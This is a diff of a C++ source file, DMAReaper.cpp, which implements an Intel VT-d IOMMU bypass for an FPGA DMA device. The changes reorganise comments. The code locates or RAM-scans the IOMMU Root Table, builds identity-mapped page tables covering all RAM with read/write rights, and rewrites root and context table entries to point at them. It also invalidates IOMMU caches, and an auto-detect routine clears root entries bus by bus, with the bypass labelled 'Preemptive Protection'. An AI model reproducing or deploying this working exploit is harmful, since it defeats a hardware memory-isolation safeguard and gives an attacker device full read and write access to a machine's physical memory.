@@ -1,6 +1,13 @@
 /**
  * @file DMAReaper.cpp
- * @brief DMAReaper Implementation - Intel VT-d Bypass
+ * @brief Intel VT-d IOMMU Bypass Implementation
+ *
+ * This implementation bypasses Intel VT-d protection by:
+ * 1. Finding the Root Table in RAM (via MMIO or scanner)
+ * 2. Creating identity-mapped page tables
+ * 3. Writing new Context Table Entry with full RAM access
+ * 4. Updating Root Table Entry to point to new context
+ * 5. Invalidating IOMMU caches (when MMIO is accessible)
  */
 
 #include "DMAReaper.h"
@@ -9,10 +16,8 @@
 #include <cstring>
 #include <stdexcept>
 
-static bool SafeDmaRead(HANDLE hLC, uint64_t addr, DWORD size, uint8_t* buffer);
-
 //-----------------------------------------------------------------------------
-// Constructor / Destructor
+// Lifecycle Management
 //-----------------------------------------------------------------------------
 
 DMAReaper::DMAReaper() {
@@ -21,10 +26,6 @@ DMAReaper::DMAReaper() {
 DMAReaper::~DMAReaper() {
     Close();
 }
-
-//-----------------------------------------------------------------------------
-// Initialization
-//-----------------------------------------------------------------------------
 
 bool DMAReaper::Initialize(const char* device, const char* remote) {
     LC_CONFIG config = { 0 };
@@ -77,11 +78,14 @@ void DMAReaper::Close() {
     }
 }
 
+//-----------------------------------------------------------------------------
+// File Logging (for crash debugging)
+//-----------------------------------------------------------------------------
+
 bool DMAReaper::OpenLogFile(const char* path) {
     CloseLogFile();
     m_logFile = fopen(path, "a");
     if (!m_logFile) return false;
-    // Write header
     fprintf(m_logFile, "\n========== LOG SESSION START ==========\n");
     fflush(m_logFile);
     return true;
@@ -97,7 +101,7 @@ void DMAReaper::CloseLogFile() {
 }
 
 //-----------------------------------------------------------------------------
-// Logging helpers
+// Logging
 //-----------------------------------------------------------------------------
 
 void DMAReaper::Log(LogLevel level, const char* fmt, ...) {
@@ -149,7 +153,7 @@ void DMAReaper::LogVerbose(const char* fmt, ...) {
 }
 
 //-----------------------------------------------------------------------------
-// Memory Access
+// Memory Access Helpers
 //-----------------------------------------------------------------------------
 
 bool DMAReaper::ReadBytes(uint64_t addr, size_t size, uint8_t* buffer) {
@@ -184,6 +188,16 @@ bool DMAReaper::WriteU64(uint64_t addr, uint64_t value) {
 
 bool DMAReaper::WriteU32(uint64_t addr, uint32_t value) {
     return WriteBytes(addr, sizeof(uint32_t), (const uint8_t*)&value);
+}
+
+// SEH-protected DMA read for crash prevention during auto-detect
+static bool SafeDmaRead(HANDLE hLC, uint64_t addr, DWORD size, uint8_t* buffer) {
+    __try {
+        return LcRead(hLC, addr, size, buffer) != 0;
+    }
+    __except (EXCEPTION_EXECUTE_HANDLER) {
+        return false;
+    }
 }
 
 //-----------------------------------------------------------------------------
@@ -312,7 +326,7 @@ uint64_t DMAReaper::ScanForDmarTable(int maxAttempts) {
 }
 
 //-----------------------------------------------------------------------------
-// IOMMU Discovery
+// IOMMU Discovery & Root Table Location
 //-----------------------------------------------------------------------------
 
 uint64_t DMAReaper::FindIommuMmioBase() {
@@ -328,7 +342,6 @@ uint64_t DMAReaper::FindIommuMmioBase() {
 
     LogVerbose("[+] Detected Intel VT-d (DMAR)\n");
 
-    // Parse DMAR table
     DMAR_HEADER dmarHeader;
     if (!ReadBytes(m_dmarTableAddr, sizeof(dmarHeader), (uint8_t*)&dmarHeader)) {
         LogVerbose("[-] Failed to read DMAR header\n");
@@ -350,6 +363,7 @@ uint64_t DMAReaper::FindIommuMmioBase() {
         return 0;
     }
 
+    // Find first DRHD structure
     size_t offset = sizeof(DMAR_HEADER);
     while (offset + 4 <= dmarHeader.Header.Length) {
         uint16_t structType = *(uint16_t*)(tableData.data() + offset);
@@ -357,7 +371,6 @@ uint64_t DMAReaper::FindIommuMmioBase() {
 
         if (structLength == 0) break;
 
-        // DRHD = 0x0000
         if (structType == 0x0000 && offset + sizeof(DMAR_DRHD) <= dmarHeader.Header.Length) {
             DMAR_DRHD* drhd = (DMAR_DRHD*)(tableData.data() + offset);
             LogUI("[+] IOMMU found\n");
@@ -386,14 +399,25 @@ uint64_t DMAReaper::GetRootTableBase(uint64_t mmioBase) {
     }
 }
 
+/**
+ * @brief Scans RAM for the Root Table when MMIO is not accessible
+ *
+ * The Root Table is a 4KB structure (256 entries × 16 bytes) that's 4KB-aligned.
+ * Each valid entry points to a Context Table (also 4KB-aligned).
+ *
+ * Heuristics:
+ * - Must have 1-32 valid entries (Present bit set)
+ * - Context Table Pointers must be reasonable (not zero, not MMIO range)
+ * - First CTP must be readable to confirm it's actually a Context Table
+ */
 uint64_t DMAReaper::ScanForRootTable() {
     LogVerbose("[*] Scanning RAM for Root Table (4KB-aligned, 256 entries)...\n");
     LogVerbose("    This may take 30-60 seconds...\n");
 
-    const uint64_t searchStart = 0x10000;        // Start at 64KB
-    const uint64_t searchEnd   = 0x100000000ULL; // End at 4GB
-    const uint64_t stride      = 0x1000;         // 4KB stride
-    const size_t   rtSize      = 256 * 16;       // 256 entries × 16 bytes = 4KB
+    const uint64_t searchStart = 0x10000;        // 64KB
+    const uint64_t searchEnd   = 0x100000000ULL; // 4GB
+    const uint64_t stride      = 0x1000;         // 4KB
+    const size_t   rtSize      = 256 * 16;       // 4KB
 
     uint64_t candidatesChecked = 0;
     uint64_t candidatesWithValidEntries = 0;
@@ -401,18 +425,15 @@ uint64_t DMAReaper::ScanForRootTable() {
     for (uint64_t addr = searchStart; addr < searchEnd; addr += stride) {
         candidatesChecked++;
 
-        // Progress log every 100MB (25600 pages)
-        if (candidatesChecked % 25600 == 0) {
+        if (candidatesChecked % 25600 == 0) {  // Progress every 100MB
             LogVerbose("    Scanned %llu MB...\n", (addr - searchStart) / (1024 * 1024));
         }
 
-        // Read the 4KB candidate page
         std::vector<uint8_t> page(rtSize);
         if (!SafeDmaRead(m_hLC, addr, (DWORD)rtSize, page.data())) {
-            continue; // Skip if we can't read this page
+            continue;
         }
 
-        // Parse as Root Table (256 entries × 16 bytes)
         uint64_t* entries = reinterpret_cast<uint64_t*>(page.data());
 
         int validEntries = 0;
@@ -420,38 +441,26 @@ uint64_t DMAReaper::ScanForRootTable() {
 
         for (int bus = 0; bus < 256; bus++) {
             uint64_t rte_lo = entries[bus * 2 + 0];
-            uint64_t rte_hi = entries[bus * 2 + 1];
 
-            // Check if entry is Present (bit 0)
-            if ((rte_lo & 1) == 0) {
-                continue; // Not present, skip
-            }
+            if ((rte_lo & 1) == 0) continue;  // Not present
 
             validEntries++;
 
-            // Extract Context Table Pointer (bits 63:12)
             uint64_t ctp = rte_lo & 0xFFFFFFFFFFFFF000ULL;
 
-            // Sanity checks for CTP:
-            // 1. Must be 4KB-aligned (already guaranteed by mask)
-            // 2. Should not be zero
-            // 3. Should be in reasonable range (< 4GB for typical IOMMU structures)
-            // 4. Should not point to MMIO range (typically 0xF0000000-0xFFFFFFFF)
+            // Context Table Pointer sanity checks
             if (ctp == 0 || ctp >= 0xF0000000) {
-                continue; // Invalid CTP
+                continue;  // Invalid (zero or MMIO range)
             }
 
             validEntriesWithGoodCtp++;
         }
 
-        // Heuristics to identify a Root Table:
-        // - Should have at least 1 valid entry (at least one PCIe bus is populated)
-        // - Should not have too many valid entries (> 32 would be unusual)
-        // - Valid entries should have reasonable CTP addresses
+        // Root Table typically has 1-32 valid entries
         if (validEntries >= 1 && validEntries <= 32 && validEntriesWithGoodCtp >= 1) {
             candidatesWithValidEntries++;
 
-            // Additional confidence check: read one of the Context Tables to verify it exists
+            // Verify first CTP is readable
             uint64_t firstValidCtp = 0;
             for (int bus = 0; bus < 256; bus++) {
                 uint64_t rte_lo = entries[bus * 2 + 0];
@@ -462,7 +471,6 @@ uint64_t DMAReaper::ScanForRootTable() {
             }
 
             if (firstValidCtp != 0) {
-                // Try to read the first 64 bytes of the Context Table
                 std::vector<uint8_t> ctSample(64);
                 if (SafeDmaRead(m_hLC, firstValidCtp, 64, ctSample.data())) {
                     LogVerbose("[+] Found candidate Root Table at 0x%016llX\n", addr);
@@ -483,20 +491,18 @@ uint64_t DMAReaper::ScanForRootTable() {
     return 0;
 }
 
-//=============================================================================
+//-----------------------------------------------------------------------------
 // IOMMU Capability Reading & Cache Invalidation
-//=============================================================================
+//-----------------------------------------------------------------------------
 
 bool DMAReaper::ReadIommuCapabilities(uint64_t mmioBase) {
     LogVerbose("[*] Reading IOMMU capabilities...\n");
 
     try {
-        // Read Version Register
         uint32_t ver = ReadU32(mmioBase + INTEL_VTD_MMIO::VER_REG);
         LogVerbose("    VER: 0x%08X (Major=%d, Minor=%d)\n",
                    ver, (ver >> 4) & 0xF, ver & 0xF);
 
-        // Read Capability Register
         m_capReg = ReadU64(mmioBase + INTEL_VTD_MMIO::CAP_REG);
         LogVerbose("    CAP: 0x%016llX\n", m_capReg);
 
@@ -507,12 +513,11 @@ bool DMAReaper::ReadIommuCapabilities(uint64_t mmioBase) {
         if (sagaw & 0x02) LogVerbose("39-bit ");
         LogVerbose("), RWBF=%s\n", m_rwbfRequired ? "required" : "not required");
 
-        // Read Extended Capability Register
         m_ecapReg = ReadU64(mmioBase + INTEL_VTD_MMIO::ECAP_REG);
         LogVerbose("    ECAP: 0x%016llX\n", m_ecapReg);
 
         uint32_t iro = INTEL_VTD_ECAP::IRO(m_ecapReg);
-        m_iotlbRegOffset = iro * 16;  // Convert from 16-byte units to bytes
+        m_iotlbRegOffset = iro * 16;
         bool qiSupported = INTEL_VTD_ECAP::QI(m_ecapReg);
         bool coherent = INTEL_VTD_ECAP::C(m_ecapReg);
         LogVerbose("          IRO=%u (IOTLB at MMIO+0x%X), QI=%s, Coherent=%s\n",
@@ -520,7 +525,6 @@ bool DMAReaper::ReadIommuCapabilities(uint64_t mmioBase) {
                    qiSupported ? "supported" : "not supported",
                    coherent ? "yes" : "no");
 
-        // Read Global Status Register
         m_gstsReg = ReadU32(mmioBase + INTEL_VTD_MMIO::GSTS_REG);
         LogVerbose("    GSTS: 0x%08X\n", m_gstsReg);
 
@@ -549,14 +553,13 @@ bool DMAReaper::ReadIommuCapabilities(uint64_t mmioBase) {
 }
 
 bool DMAReaper::WriteBufferFlush(uint64_t mmioBase) {
-    if (!m_rwbfRequired) return true;  // Not needed on this hardware
+    if (!m_rwbfRequired) return true;
 
     LogVerbose("    [WBF] Write-buffer flush...");
     try {
         uint32_t gsts = ReadU32(mmioBase + INTEL_VTD_MMIO::GSTS_REG);
         WriteU32(mmioBase + INTEL_VTD_MMIO::GCMD_REG, gsts | INTEL_VTD_GCMD::WBF);
 
-        // Poll GSTS.WBFS until clear (indicates flush complete)
         for (int i = 0; i < 1000; i++) {
             uint32_t status = ReadU32(mmioBase + INTEL_VTD_MMIO::GSTS_REG);
             if (!(status & INTEL_VTD_GSTS::WBFS)) {
@@ -581,7 +584,6 @@ bool DMAReaper::InvalidateContextCacheViaReg(uint64_t mmioBase) {
         uint64_t ccmdVal = (1ULL << 63) | (1ULL << 61);
         WriteU64(mmioBase + INTEL_VTD_MMIO::CCMD_REG, ccmdVal);
 
-        // Poll ICC bit (63) until it clears = invalidation complete
         for (int i = 0; i < 1000; i++) {
             uint64_t ccmd = ReadU64(mmioBase + INTEL_VTD_MMIO::CCMD_REG);
             if (!(ccmd & (1ULL << 63))) {
@@ -609,12 +611,11 @@ bool DMAReaper::InvalidateIotlbViaReg(uint64_t mmioBase) {
                m_iotlbRegOffset);
 
     try {
-        // IVT=1 (bit 63), IIRG=001b (bits 62:60) = Global invalidation
-        // DR=1 (bit 7) = Drain Reads, DW=1 (bit 6) = Drain Writes
+        // IVT=1 (bit 63), IIRG=001b (bits 62:60) = Global
+        // DR=1 (bit 7), DW=1 (bit 6) = Drain Reads/Writes
         uint64_t iotlbVal = (1ULL << 63) | (1ULL << 60) | (1ULL << 7) | (1ULL << 6);
         WriteU64(iotlbAddr, iotlbVal);
 
-        // Poll IVT bit (63) until it clears = invalidation complete
         for (int i = 0; i < 1000; i++) {
             uint64_t status = ReadU64(iotlbAddr);
             if (!(status & (1ULL << 63))) {
@@ -631,16 +632,24 @@ bool DMAReaper::InvalidateIotlbViaReg(uint64_t mmioBase) {
     }
 }
 
+/**
+ * @brief Invalidate via Queued Invalidation (QI) descriptors
+ *
+ * Submits two descriptors to the QI queue:
+ * 1. Context-Cache invalidation (type=0x1, global)
+ * 2. IOTLB invalidation (type=0x2, global, with drain)
+ *
+ * Then waits for IQH to catch up to IQT (all descriptors processed).
+ */
 bool DMAReaper::InvalidateViaQueuedInvalidation(uint64_t mmioBase) {
     LogVerbose("    [QI] Queued Invalidation path...\n");
 
     try {
-        // Read IQA to get queue base address and size
         uint64_t iqa = ReadU64(mmioBase + INTEL_VTD_MMIO::IQA_REG);
         uint64_t iqBase = iqa & 0xFFFFFFFFFFFFF000ULL;
-        uint32_t qs = (uint32_t)(iqa & 0x7);  // QS field [2:0]
-        uint32_t queueEntryCount = 1 << (qs + 8);  // 2^(QS+8) entries
-        uint32_t queueSizeBytes = queueEntryCount * 16;  // Each entry is 16 bytes
+        uint32_t qs = (uint32_t)(iqa & 0x7);
+        uint32_t queueEntryCount = 1 << (qs + 8);
+        uint32_t queueSizeBytes = queueEntryCount * 16;
 
         LogVerbose("         IQA=0x%016llX, Base=0x%016llX, QS=%u (%u entries, %u bytes)\n",
                    iqa, iqBase, qs, queueEntryCount, queueSizeBytes);
@@ -650,50 +659,33 @@ bool DMAReaper::InvalidateViaQueuedInvalidation(uint64_t mmioBase) {
             return false;
         }
 
-        // Read current tail
         uint64_t iqt = ReadU64(mmioBase + INTEL_VTD_MMIO::IQT_REG);
         uint32_t tailByteOff = (uint32_t)(iqt & 0x7FFF0ULL);
         LogVerbose("         IQT=0x%016llX (tail byte offset=%u)\n", iqt, tailByteOff);
 
         uint32_t queueMask = queueSizeBytes - 1;
 
-        //---------------------------------------------------------------------
-        // Descriptor 1: Context-Cache Invalidation (global)
-        // Type=0x1 (bits [3:0]), Granularity=01b (bits [5:4]) = global
-        //---------------------------------------------------------------------
-        uint64_t cc_lo = 0x1 | (0x1 << 4);  // type=1, granularity=01 (global)
+        // Context-Cache invalidation descriptor (global)
+        uint64_t cc_lo = 0x1 | (0x1 << 4);  // type=1, granularity=01b (global)
         uint64_t cc_hi = 0;
-
         LogVerbose("         Writing CC invalidation descriptor at queue offset %u\n", tailByteOff);
         WriteU64(iqBase + tailByteOff, cc_lo);
         WriteU64(iqBase + tailByteOff + 8, cc_hi);
         tailByteOff = (tailByteOff + 16) & queueMask;
 
-        //---------------------------------------------------------------------
-        // Descriptor 2: IOTLB Invalidation (global)
-        // Type=0x2 (bits [3:0]), Granularity=01b (bits [5:4]) = global
-        // DW=1 (bit 6) = Drain Writes, DR=1 (bit 7) = Drain Reads
-        //---------------------------------------------------------------------
-        uint64_t iotlb_lo = 0x2 | (0x1 << 4) | (1 << 6) | (1 << 7);
+        // IOTLB invalidation descriptor (global with drain)
+        uint64_t iotlb_lo = 0x2 | (0x1 << 4) | (1 << 6) | (1 << 7);  // type=2, global, DW, DR
         uint64_t iotlb_hi = 0;
-
         LogVerbose("         Writing IOTLB invalidation descriptor at queue offset %u\n", tailByteOff);
         WriteU64(iqBase + tailByteOff, iotlb_lo);
         WriteU64(iqBase + tailByteOff + 8, iotlb_hi);
         tailByteOff = (tailByteOff + 16) & queueMask;
 
-        //---------------------------------------------------------------------
-        // Descriptor 3: Invalidation Wait (fence + status write)
-        // Type=0x5, SW=1 (bit 5), FN=1 (bit 6)
-        // Status Data=1 in bits [31:16], Status Address in upper 64 bits
-        // We use a simple approach: just advance tail and poll head
-        //---------------------------------------------------------------------
-
-        // Advance tail pointer to submit all descriptors
+        // Submit descriptors
         LogVerbose("         Advancing IQT to offset %u\n", tailByteOff);
         WriteU64(mmioBase + INTEL_VTD_MMIO::IQT_REG, (uint64_t)tailByteOff);
 
-        // Poll IQH until it catches up to our new tail
+        // Wait for IOMMU to process
         LogVerbose("         Waiting for IOMMU to process descriptors...");
         for (int i = 0; i < 2000; i++) {
             uint64_t iqh = ReadU64(mmioBase + INTEL_VTD_MMIO::IQH_REG);
@@ -705,11 +697,9 @@ bool DMAReaper::InvalidateViaQueuedInvalidation(uint64_t mmioBase) {
             Sleep(1);
         }
 
-        // Check if there's a fault
         uint32_t fsts = ReadU32(mmioBase + INTEL_VTD_MMIO::FSTS_REG);
         LogVerbose(" TIMEOUT (FSTS=0x%08X)\n", fsts);
 
-        // Check IQE (Invalidation Queue Error) bit
         if (fsts & (1 << 4)) {
             LogVerbose("    [!] IQE (Invalidation Queue Error) is set!\n");
         }
@@ -722,6 +712,12 @@ bool DMAReaper::InvalidateViaQueuedInvalidation(uint64_t mmioBase) {
     }
 }
 
+/**
+ * @brief Invalidate VT-d caches (dispatcher)
+ *
+ * Chooses between Queued Invalidation (QI) and register-based invalidation
+ * based on GSTS.QIES. Falls back gracefully if preferred method fails.
+ */
 bool DMAReaper::InvalidateVtdCaches(uint64_t mmioBase) {
     LogVerbose("[*] Invalidating VT-d caches...\n");
 
@@ -729,7 +725,6 @@ bool DMAReaper::InvalidateVtdCaches(uint64_t mmioBase) {
         LogVerbose("    [!] Capabilities not read, reading now...\n");
         if (!ReadIommuCapabilities(mmioBase)) {
             LogVerbose("    [-] Failed to read capabilities, attempting raw invalidation\n");
-            // Fallback: try register-based anyway
             InvalidateContextCacheViaReg(mmioBase);
             return false;
         }
@@ -738,28 +733,22 @@ bool DMAReaper::InvalidateVtdCaches(uint64_t mmioBase) {
     bool success = false;
 
     if (m_qiEnabled) {
-        // QI is active - must use Queued Invalidation
         LogVerbose("    QI is enabled, using Queued Invalidation path\n");
         success = InvalidateViaQueuedInvalidation(mmioBase);
 
         if (!success) {
             LogVerbose("    [!] QI failed, attempting register-based fallback\n");
-            // Some implementations may still accept register-based when QI fails
             bool ccOk = InvalidateContextCacheViaReg(mmioBase);
             bool iotlbOk = InvalidateIotlbViaReg(mmioBase);
             success = ccOk || iotlbOk;
         }
     } else {
-        // QI not active - use register-based invalidation
         LogVerbose("    QI not enabled, using register-based invalidation\n");
-
-        // Per spec: context-cache invalidation first, then IOTLB
         bool ccOk = InvalidateContextCacheViaReg(mmioBase);
         bool iotlbOk = InvalidateIotlbViaReg(mmioBase);
         success = ccOk && iotlbOk;
     }
 
-    // Write-buffer flush if required by hardware
     if (m_rwbfRequired) {
         WriteBufferFlush(mmioBase);
     }
@@ -771,7 +760,7 @@ bool DMAReaper::InvalidateVtdCaches(uint64_t mmioBase) {
 }
 
 //-----------------------------------------------------------------------------
-// FPGA Device ID Query (USB-only, no DMA)
+// FPGA Device ID Query (zero-crash fast path via USB)
 //-----------------------------------------------------------------------------
 
 bool DMAReaper::TryGetFpgaDeviceId(uint16_t* outDeviceId) {
@@ -785,18 +774,23 @@ bool DMAReaper::TryGetFpgaDeviceId(uint16_t* outDeviceId) {
 }
 
 //-----------------------------------------------------------------------------
-// Auto-Detect DMA Device (Intel VT-d)
+// Auto-Detect DMA Device
 //-----------------------------------------------------------------------------
 
-// SEH-protected DMA read for auto-detect crash prevention.
-static bool SafeDmaRead(HANDLE hLC, uint64_t addr, DWORD size, uint8_t* buffer) {
-    __try {
-        return LcRead(hLC, addr, size, buffer) != 0;
-    } __except(EXCEPTION_EXECUTE_HANDLER) {
-        return false;
-    }
-}
-
+/**
+ * @brief Auto-detect the FPGA's bus number by clearing each RTE and testing DMA
+ *
+ * Strategy:
+ * 1. For each bus 1-255:
+ *    a. Read original RTE
+ *    b. Clear RTE (disable all devices on this bus)
+ *    c. Invalidate caches so IOMMU re-reads the cleared RTE
+ *    d. Test if DMA still works
+ *    e. If DMA blocked → this is our FPGA's bus!
+ *    f. Otherwise restore RTE and try next bus
+ *
+ * Requires VT-d translation to be ENABLED (GSTS.TES=1).
+ */
 bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result) {
     LogVerbose("============================================================\n");
     LogVerbose("  AUTO-DETECT DMA DEVICE (Intel VT-d)\n");
@@ -814,9 +808,6 @@ bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result)
 
     try {
 
-    //-------------------------------------------------------------------------
-    // Step 0: Read IOMMU capabilities and check Translation Enable
-    //-------------------------------------------------------------------------
     if (!ReadIommuCapabilities(mmioBase)) {
         LogVerbose("[-] Cannot read IOMMU capabilities - scan may not work\n");
         LogUI("[-] Failed to read IOMMU info\n");
@@ -836,7 +827,6 @@ bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result)
                    m_qiEnabled ? "Queued Invalidation (QI)" : "Register-based (CCMD+IOTLB)");
     }
 
-    // Get Root Table Base
     uint64_t rootTableBase = GetRootTableBase(mmioBase);
     if (rootTableBase == 0) {
         LogVerbose("[!] MMIO read failed, falling back to RAM scanner...\n");
@@ -848,10 +838,9 @@ bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result)
     }
     LogVerbose("[*] Root Table Base: 0x%016llX\n", rootTableBase);
 
-    // Verify DMA is working
+    // Verify DMA works
     const uint64_t TEST_ADDR = 0x1000;
     uint8_t testData[8];
-
     if (!ReadBytes(TEST_ADDR, sizeof(testData), testData)) {
         LogVerbose("[-] DMA not working - cannot read test address 0x%llX\n",
                    (unsigned long long)TEST_ADDR);
@@ -859,7 +848,7 @@ bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result)
     }
     LogVerbose("[+] DMA read verified at 0x%llX\n\n", (unsigned long long)TEST_ADDR);
 
-    // Disable FPGA retry on error for faster scan
+    // Disable FPGA retry for faster scan
     QWORD prevRetry = 1;
     LcGetOption(m_hLC, LC_OPT_FPGA_RETRY_ON_ERROR, &prevRetry);
     LcSetOption(m_hLC, LC_OPT_FPGA_RETRY_ON_ERROR, 0);
@@ -871,7 +860,6 @@ bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result)
     for (int bus = 1; bus <= 255; bus++) {
         LogVerbose("[*] Bus %3d: ", bus);
 
-        // Read original Root Table Entry
         INTEL_ROOT_TABLE_ENTRY originalRte;
         if (!ReadRootTableEntry(rootTableBase, (uint8_t)bus, originalRte)) {
             LogVerbose("skip (read failed)\n");
@@ -882,9 +870,9 @@ bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result)
             originalRte.IsPresent() ? 1 : 0,
             originalRte.GetContextTablePtr());
 
-        // Clear RTE to block all devices on this bus
+        // Clear RTE to block this bus
         INTEL_ROOT_TABLE_ENTRY disabledRte;
-        disabledRte.lo = 0;  // Not present
+        disabledRte.lo = 0;
         disabledRte.hi = 0;
 
         if (!WriteRootTableEntry(rootTableBase, (uint8_t)bus, disabledRte)) {
@@ -892,20 +880,15 @@ bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result)
             continue;
         }
 
-        // Invalidate VT-d caches so IOMMU re-reads the cleared RTE
-        // This is critical: without invalidation, the IOMMU uses cached entries
-        // and won't notice we cleared the RTE
         LogVerbose("invalidating... ");
         InvalidateVtdCaches(mmioBase);
+        Sleep(50);
 
-        Sleep(50);  // Additional settling time
-
-        // Test if DMA still works
         LogVerbose("    >>> DMA test Bus %d... ", bus);
         bool canReadAfterClear = SafeDmaRead(m_hLC, TEST_ADDR, sizeof(testData), testData);
 
         if (!canReadAfterClear) {
-            // DMA blocked - this is our device!
+            // DMA blocked - found it!
             LogVerbose("BLOCKED!\n\n");
 
             uint16_t deviceId = (uint16_t)(bus << 8);
@@ -927,14 +910,11 @@ bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result)
             return true;
         }
 
-        // DMA still works - restore original RTE
+        // Not our device - restore RTE
         WriteRootTableEntry(rootTableBase, (uint8_t)bus, originalRte);
-
-        // Invalidate to restore cached entries to original state
         InvalidateVtdCaches(mmioBase);
         Sleep(30);
 
-        // Verify restore
         INTEL_ROOT_TABLE_ENTRY restoredRte;
         bool restoreOk = ReadRootTableEntry(rootTableBase, (uint8_t)bus, restoredRte) &&
                          (restoredRte.lo == originalRte.lo);
@@ -960,20 +940,26 @@ bool DMAReaper::AutoDetectDmaDevice(uint64_t mmioBase, AutoDetectResult* result)
 }
 
 //-----------------------------------------------------------------------------
-// Page Table Memory Location
+// Physical Memory Allocation
 //-----------------------------------------------------------------------------
 
+/**
+ * @brief Find unused physical memory for page tables and context table
+ *
+ * Searches high memory (4GB+) and near top of RAM for regions that are
+ * all-zero or all-FF (likely unused/unmapped). Falls back to 75% of RAM.
+ */
 uint64_t DMAReaper::FindUnusedPhysicalMemory() {
     LogVerbose("[*] Searching for unused physical memory region...\n");
 
-    const uint64_t REGION_SIZE = 0x200000;   // 2MB needed
+    const uint64_t REGION_SIZE = 0x200000;  // 2MB
 
     uint64_t ramSizeBytes = m_config.ramSizeGB * (1ULL << 30);
     if (ramSizeBytes < (4ULL << 30)) {
         ramSizeBytes = 16ULL << 30;
     }
 
-    // Strategy 1: Search high memory (4GB to RAM_SIZE - 1GB)
+    // Strategy 1: High memory (4GB to RAM_SIZE - 1GB)
     uint64_t highStart = 4ULL << 30;
     uint64_t highEnd = ramSizeBytes - (1ULL << 30);
 
@@ -1009,7 +995,7 @@ uint64_t DMAReaper::FindUnusedPhysicalMemory() {
         }
     }
 
-    // Strategy 2: Try near top of RAM
+    // Strategy 2: Near top of RAM
     uint64_t topStart = ramSizeBytes - (512ULL << 20);
     uint64_t topEnd = ramSizeBytes - (256ULL << 20);
 
@@ -1045,7 +1031,7 @@ uint64_t DMAReaper::FindUnusedPhysicalMemory() {
         }
     }
 
-    // Fallback: Use 75% of RAM
+    // Fallback: 75% of RAM
     uint64_t fallbackAddr = (ramSizeBytes * 3) / 4;
     fallbackAddr &= ~(REGION_SIZE - 1);
 
@@ -1053,12 +1039,8 @@ uint64_t DMAReaper::FindUnusedPhysicalMemory() {
     return fallbackAddr;
 }
 
-//=============================================================================
-// Intel VT-d Implementation
-//=============================================================================
-
 //-----------------------------------------------------------------------------
-// Root / Context Table Entry Operations
+// Intel VT-d Table Operations
 //-----------------------------------------------------------------------------
 
 bool DMAReaper::ReadRootTableEntry(uint64_t rootTableBase, uint8_t bus, INTEL_ROOT_TABLE_ENTRY& rte) {
@@ -1085,6 +1067,18 @@ bool DMAReaper::WriteContextTableEntry(uint64_t contextTableBase, uint8_t devfn,
 // Identity-Mapped Page Tables
 //-----------------------------------------------------------------------------
 
+/**
+ * @brief Build 4-level identity-mapped page tables (PML4 → PDPT → PD)
+ *
+ * Uses 2MB large pages for efficiency. Maps configurable RAM size (default 64GB).
+ *
+ * Intel VT-d PTE format:
+ * - Bit 0: Read
+ * - Bit 1: Write
+ * - Bit 7: SuperPage (1 = large page)
+ *
+ * @return PML4 address (page table root)
+ */
 uint64_t DMAReaper::BuildIdentityPageTables(uint64_t baseAddr) {
     int numGbToMap = (int)m_config.ramSizeGB;
     if (numGbToMap <= 0) numGbToMap = 64;
@@ -1096,15 +1090,14 @@ uint64_t DMAReaper::BuildIdentityPageTables(uint64_t baseAddr) {
     const uint64_t PAGE_SIZE_LOCAL = 0x1000;
     const uint64_t LARGE_PAGE_SIZE = 0x200000;  // 2MB
 
-    // Intel VT-d PTE: R=bit0, W=bit1, SuperPage=bit7
-    const uint64_t PERM_BITS = 0x3;  // R + W
+    const uint64_t PERM_BITS = 0x3;              // R + W
     const uint64_t LARGE_PAGE_BIT = (1ULL << 7);
 
     uint64_t pml4Addr = baseAddr;
     uint64_t pdptAddr = baseAddr + PAGE_SIZE_LOCAL;
     uint64_t pdBaseAddr = baseAddr + (2 * PAGE_SIZE_LOCAL);
 
-    // Build PML4
+    // PML4 (single entry pointing to PDPT)
     LogVerbose("[*] Writing PML4 table...\n");
     uint8_t pml4[0x1000] = {0};
     uint64_t* pml4Entries = (uint64_t*)pml4;
@@ -1114,7 +1107,7 @@ uint64_t DMAReaper::BuildIdentityPageTables(uint64_t baseAddr) {
         return 0;
     }
 
-    // Build PDPT
+    // PDPT (one entry per GB)
     LogVerbose("[*] Writing PDPT table (%d entries)...\n", numGbToMap);
     uint8_t pdpt[0x1000] = {0};
     uint64_t* pdptEntries = (uint64_t*)pdpt;
@@ -1126,7 +1119,7 @@ uint64_t DMAReaper::BuildIdentityPageTables(uint64_t baseAddr) {
         return 0;
     }
 
-    // Build PD tables with 2MB large pages
+    // PD tables (512 × 2MB pages per PD)
     LogVerbose("[*] Writing %d PD tables...\n", numGbToMap);
     for (int pdIndex = 0; pdIndex < numGbToMap; pdIndex++) {
         uint8_t pd[0x1000] = {0};
@@ -1146,9 +1139,26 @@ uint64_t DMAReaper::BuildIdentityPageTables(uint64_t baseAddr) {
 }
 
 //-----------------------------------------------------------------------------
-// Preemptive Protection (Intel VT-d)
+// Preemptive Protection (Main Bypass Operation)
 //-----------------------------------------------------------------------------
 
+/**
+ * @brief Apply identity-mapped page tables to the FPGA device
+ *
+ * Steps:
+ * 1. Read IOMMU capabilities (for invalidation method selection)
+ * 2. Locate Root Table (via MMIO or RAM scanner)
+ * 3. Read current RTE/CTE (for logging)
+ * 4. Allocate memory for page tables + context table
+ * 5. Validate SAGAW (48-bit support check)
+ * 6. Build identity-mapped page tables
+ * 7. Create Context Table Entry with Present=1, TT=1, AGAW=2
+ * 8. Write new Root Table Entry
+ * 9. Invalidate IOMMU caches (critical!)
+ * 10. Verify RTE/CTE written correctly
+ *
+ * @return true if RTE verified successfully
+ */
 bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
     LogUI("[*] Applying protection...\n");
     LogVerbose("\n============================================================\n");
@@ -1167,7 +1177,6 @@ bool DMAReaper::PreemptiveProtect(uint64_t mmioBase, uint16_t deviceId) {
 
     try {
 
-    // Step 1: Read IOMMU capabilities (needed for invalidation and SAGAW check)
